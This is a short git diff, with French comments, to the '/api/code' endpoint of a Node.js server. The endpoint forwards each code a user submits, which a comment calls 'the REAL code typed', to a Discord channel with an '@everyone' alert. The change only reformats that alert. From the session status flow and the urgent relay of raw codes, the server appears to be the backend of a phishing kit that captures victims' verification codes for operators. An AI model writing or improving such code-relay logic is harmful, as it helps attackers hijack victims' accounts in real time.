@@ -231,7 +231,6 @@ app.post("/api/code", async (req, res) => {
   if (s) {
     s.status = "code_submitted";
     
-    // On envoie le VRAI code tapé sur Discord avec le ping
     const channel = process.env.DISCORD_CHANNEL_ID;
     if (channel && code) {
       const alertPayload = {
@@ -241,9 +240,13 @@ app.post("/api/code", async (req, res) => {
           {
             type: 17,
             components: [
-              { type: 10, content: "@everyone" },
+              // On met le @everyone avec un saut de ligne, en haut du container
+              { type: 10, content: `@everyone\n` },
+              // Les infos de base
               { type: 10, content: s.message },
+              // Le séparateur
               { type: 14, divider: true, spacing: 2 },
+              // Le code
               { type: 10, content: `<:valide:1578831495047544862> **Code :** \`${code}\`` }
             ]
           }
